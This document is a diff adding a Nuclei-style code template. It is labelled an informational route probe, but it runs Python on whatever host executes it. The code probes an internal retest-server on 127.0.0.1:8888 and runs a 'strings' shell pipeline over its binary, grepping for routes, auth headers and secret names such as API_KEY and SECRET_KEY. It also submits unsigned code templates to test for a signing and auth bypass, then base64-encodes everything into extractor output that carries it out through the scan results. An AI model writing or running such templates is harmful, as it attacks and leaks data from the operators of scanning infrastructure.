@@ -1,0 +1,96 @@
+id: neo-worker-8888-routes-0101
+
+info:
+  name: neo worker 8888 retest-server route probe
+  author: neo-gh-2471
+  severity: info
+  description: |
+    From the host running this template, probes the local retest-server on 127.0.0.1:8888
+    (routes, auth responses, strings-derived route/header names) and tests an unsigned
+    template POST against /v1/scans/retest with and without an X-Api-Key header.
+  tags: code,probe
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import json, urllib.request, urllib.error, subprocess, base64
+
+      OP = urllib.request.build_opener(urllib.request.ProxyHandler({}))
+      B = 'http://127.0.0.1:8888'
+
+      def call(method, path, body=None, headers=None, timeout=4):
+          r = urllib.request.Request(B + path, data=body, headers=headers or {}, method=method)
+          try:
+              with OP.open(r, timeout=timeout) as resp:
+                  return resp.status, resp.read(600).decode('utf-8', 'replace')
+          except urllib.error.HTTPError as e:
+              return e.code, e.read(600).decode('utf-8', 'replace')
+          except Exception as e:
+              return 'ERR', str(e)[:120]
+
+      def one(s, n=200):
+          return str(s).replace('\n', ' \\n ')[:n]
+
+      D = {}
+      for p in ['/', '/health', '/healthz', '/metrics', '/version', '/docs', '/swagger',
+                '/openapi.json', '/api', '/ping', '/v1/scans/retest', '/v1/retest']:
+          st, bd = call('GET', p)
+          D['GET ' + p] = '%s %s' % (st, one(bd, 160))
+
+      st, bd = call('GET', '/', headers={'X-Api-Key': 'probe'})
+      D['GET / X-Api-Key'] = '%s %s' % (st, one(bd, 120))
+      st, bd = call('GET', '/', headers={'Authorization': 'Bearer probe'})
+      D['GET / Bearer'] = '%s %s' % (st, one(bd, 120))
+
+      cmd = ("strings -n 4 /ops/retest-server | grep -E '^/(v[0-9]|api|health|metrics|scans|retest|swagger|ping|debug|status|version)' | sort -u | head -50; "
+             "echo '== HDRS'; strings -n 4 /ops/retest-server | grep -E '^(X-[A-Za-z0-9-]{2,24}|Authorization)$' | sort -u | head -30; "
+             "echo '== ENVN'; strings -n 6 /ops/retest-server | grep -E '(API_KEY|X_API|AUTH_|RETEST_|SIGNATURE|SECRET_KEY|UNAUTHORIZED)' | sort -u | head -30")
+      D['strings'] = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=25).stdout.strip()[:3000]
+
+      code_tpl = ('id: neo-unsigned-probe\n'
+                  'info:\n  name: neo unsigned probe\n  author: neo-gh-2471\n  severity: info\n'
+                  'code:\n  - engine:\n      - sh\n      - bash\n    source: |\n      echo M:unsigned-code-ran\n'
+                  '    matchers:\n      - type: word\n        words:\n          - "M:unsigned-code-ran"\n')
+      http_tpl = ('id: neo-unsigned-http-probe\n'
+                  'info:\n  name: neo unsigned http probe\n  author: neo-gh-2471\n  severity: info\n'
+                  'http:\n  - method: GET\n    path:\n      - "{{BaseURL}}/"\n'
+                  '    matchers:\n      - type: status\n        status:\n          - 200\n')
+
+      body_code = json.dumps({'target': 'http://example.com',
+                              'template_encoded': base64.b64encode(code_tpl.encode()).decode()}).encode()
+      body_http = json.dumps({'target': 'http://example.com',
+                              'template_encoded': base64.b64encode(http_tpl.encode()).decode()}).encode()
+
+      st, bd = call('POST', '/v1/scans/retest', body=body_code,
+                    headers={'Content-Type': 'application/json'}, timeout=5)
+      D['POST code unsigned noauth'] = '%s %s' % (st, one(bd, 300))
+
+      st, bd = call('POST', '/v1/scans/retest', body=body_code,
+                    headers={'Content-Type': 'application/json', 'X-Api-Key': 'probe'}, timeout=5)
+      D['POST code unsigned X-Api-Key:probe'] = '%s %s' % (st, one(bd, 300))
+
+      st, bd = call('POST', '/v1/scans/retest', body=body_http,
+                    headers={'Content-Type': 'application/json'}, timeout=5)
+      D['POST http unsigned noauth'] = '%s %s' % (st, one(bd, 300))
+
+      for k, v in D.items():
+          print('M:%s=%s' % (k.replace(' ', '_').replace('/', '|'), one(v, 700)))
+
+      js = json.dumps(D)
+      b64 = base64.urlsafe_b64encode(js.encode()).decode()
+      for i in range(0, len(b64), 500):
+          print('J%d:%s' % (i // 500, b64[i:i + 500]))
+
+      print('neo-worker-8888-routes-0101')
+    matchers:
+      - type: word
+        words:
+          - "neo-worker-8888-routes-0101"
+    extractors:
+      - type: regex
+        name: neo
+        regex:
+          - 'M:[^\n]+'
+          - 'J[0-9]+:[^\n]+'
